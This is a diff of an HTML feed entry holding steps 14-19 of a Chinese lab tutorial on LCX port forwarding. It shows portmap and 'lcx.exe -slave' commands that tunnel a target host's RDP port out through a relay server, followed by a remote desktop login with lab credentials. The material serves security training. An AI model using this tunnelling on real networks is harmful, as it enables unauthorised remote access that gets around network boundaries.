+<h4 id="14-执行命令portmap--m-2--p1-3950--h2-19216812217--p2-3951将公网服务器的3950端口监听到的数据转发到端口3951如图所示">14. 执行命令./portmap -m 2 -p1 3950 -h2 192.168.122.17 -p2 3951，将公网服务器的3950端口监听到的数据，转发到端口3951，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9f7cc413c460.webp">
+    <img src="/images/security/sec-9f7cc413c460.webp"
+         alt="LCX 端口转发（实训）：14. 执行命令./portmap -m 2 -p1 3950 -h2 192.168.12…"
+         
+         loading="lazy" decoding="async" width="1024" height="133"/>
+</a>
 </p>
-<h4 id="15-登录拓扑图左侧的攻击端主机在目标主机的命令执行界面执行命令cd-c切换目录至lcxexe工具所在的目录再执行命令lcxexe--slave-19216812217-3950-19216812218-3389将目标主机的3389端口转发到公网服务器的3950端口如图所示这样就形成了目标主机的3389端口将接收的数据转发到公网服务器的3950端口3950端口在传递给3951端口攻击端连接3951端口即可获取数据">15. 登录拓扑图左侧的攻击端主机，在目标主机的命令执行界面执行命令cd c:\\，切换目录至lcx.exe工具所在的目录。再执行命令lcx.exe -slave 192.168.122.17 3950 192.168.122.18 3389，将目标主机的3389端口转发到公网服务器的3950端口，如图所示。这样就形成了目标主机的3389端口将接收的数据转发到公网服务器的3950端口，3950端口在传递给3951端口，攻击端连接3951端口即可获取数据。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-5225bd0fd717.webp">
-        <img src="/images/security/sec-5225bd0fd717.webp"
-             alt="LCX 端口转发（实训）：15. 登录拓扑图左侧的攻击端主机，在目标主机的命令执行界面执行命令cd c:\\，切换…"
-             
-             loading="lazy" decoding="async" width="1303" height="307"/>
-    </a>
-</div>
+<h4 id="15-登录拓扑图左侧的攻击端主机在目标主机的命令执行界面执行命令cd-c切换目录至lcxexe工具所在的目录再执行命令lcxexe--slave-19216812217-3950-19216812218-3389将目标主机的3389端口转发到公网服务器的3950端口如图所示这样就形成了目标主机的3389端口将接收的数据转发到公网服务器的3950端口3950端口在传递给3951端口攻击端连接3951端口即可获取数据">15. 登录拓扑图左侧的攻击端主机，在目标主机的命令执行界面执行命令cd c:\\，切换目录至lcx.exe工具所在的目录。再执行命令lcx.exe -slave 192.168.122.17 3950 192.168.122.18 3389，将目标主机的3389端口转发到公网服务器的3950端口，如图所示。这样就形成了目标主机的3389端口将接收的数据转发到公网服务器的3950端口，3950端口在传递给3951端口，攻击端连接3951端口即可获取数据。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-5225bd0fd717.webp">
+    <img src="/images/security/sec-5225bd0fd717.webp"
+         alt="LCX 端口转发（实训）：15. 登录拓扑图左侧的攻击端主机，在目标主机的命令执行界面执行命令cd c:\\，切换…"
+         
+         loading="lazy" decoding="async" width="1303" height="307"/>
+</a>
 </p>
-<h4 id="16-在攻击端重新打开一个命令终端执行命令rdesktop-192168122173951首次连接需要确认信任证书输入yes-连接公网服务器的3951端口接收数据连接至目标主机的3389端口最终实现远程桌面连接目标主机如图所示">16. 在攻击端重新打开一个命令终端，执行命令rdesktop 192.168.122.17:3951，首次连接需要确认信任证书，输入yes 。连接公网服务器的3951端口，接收数据，连接至目标主机的3389端口，最终实现远程桌面连接目标主机。如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-ba50efbdc7eb.webp">
-        <img src="/images/security/sec-ba50efbdc7eb.webp"
-             alt="LCX 端口转发（实训）：16. 在攻击端重新打开一个命令终端，执行命令rdesktop 192.168.122.17…"
-             
-             loading="lazy" decoding="async" width="1051" height="340"/>
-    </a>
-</div>
+<h4 id="16-在攻击端重新打开一个命令终端执行命令rdesktop-192168122173951首次连接需要确认信任证书输入yes-连接公网服务器的3951端口接收数据连接至目标主机的3389端口最终实现远程桌面连接目标主机如图所示">16. 在攻击端重新打开一个命令终端，执行命令rdesktop 192.168.122.17:3951，首次连接需要确认信任证书，输入yes 。连接公网服务器的3951端口，接收数据，连接至目标主机的3389端口，最终实现远程桌面连接目标主机。如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-ba50efbdc7eb.webp">
+    <img src="/images/security/sec-ba50efbdc7eb.webp"
+         alt="LCX 端口转发（实训）：16. 在攻击端重新打开一个命令终端，执行命令rdesktop 192.168.122.17…"
+         
+         loading="lazy" decoding="async" width="1051" height="340"/>
+</a>
 </p>
-<h4 id="17-页面会跳转至登录界面单击其他用户按钮如图所示">17. 页面会跳转至登录界面，单击【其他用户】按钮，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-cc018a7642a7.webp">
-        <img src="/images/security/sec-cc018a7642a7.webp"
-             alt="LCX 端口转发（实训）：17. 页面会跳转至登录界面，单击【其他用户】按钮，如图所示。 配图 18"
-             
-             loading="lazy" decoding="async" width="708" height="492"/>
-    </a>
-</div>
+<h4 id="17-页面会跳转至登录界面单击其他用户按钮如图所示">17. 页面会跳转至登录界面，单击【其他用户】按钮，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-cc018a7642a7.webp">
+    <img src="/images/security/sec-cc018a7642a7.webp"
+         alt="LCX 端口转发（实训）：17. 页面会跳转至登录界面，单击【其他用户】按钮，如图所示。 配图 18"
+         
+         loading="lazy" decoding="async" width="708" height="492"/>
+</a>
 </p>
-<h4 id="18-输入用户名密码administratorcom1234输入完成后单击右侧箭头按钮如图所示">18. 输入用户名/密码：administrator/com.1234，输入完成后单击右侧箭头按钮，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a5f08a84707e.webp">
-        <img src="/images/security/sec-a5f08a84707e.webp"
-             alt="LCX 端口转发（实训）：18. 输入用户名/密码：administrator/com.1234，输入完成后单击右侧箭…"
-             
-             loading="lazy" decoding="async" width="541" height="667"/>
-    </a>
-</div>
+<h4 id="18-输入用户名密码administratorcom1234输入完成后单击右侧箭头按钮如图所示">18. 输入用户名/密码：administrator/com.1234，输入完成后单击右侧箭头按钮，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a5f08a84707e.webp">
+    <img src="/images/security/sec-a5f08a84707e.webp"
+         alt="LCX 端口转发（实训）：18. 输入用户名/密码：administrator/com.1234，输入完成后单击右侧箭…"
+         
+         loading="lazy" decoding="async" width="541" height="667"/>
+</a>
 </p>
-<h4 id="19-远程桌面连接成功如图所示">19. 远程桌面连接成功，如图所示。</h4><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2563233a0af2.webp">
-        <img src="/images/security/sec-2563233a0af2.webp"
-             alt="LCX 端口转发（实训）：19. 远程桌面连接成功，如图所示。 配图 20"
-             
-             loading="lazy" decoding="async" width="1440" height="1031"/>
-    </a>
-</div>
+<h4 id="19-远程桌面连接成功如图所示">19. 远程桌面连接成功，如图所示。</h4><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2563233a0af2.webp">
+    <img src="/images/security/sec-2563233a0af2.webp"
+         alt="LCX 端口转发（实训）：19. 远程桌面连接成功，如图所示。 配图 20"
+         
+         loading="lazy" decoding="async" width="1440" height="1031"/>
+</a>
 </p>
 ]]></content:encoded>
     </item>
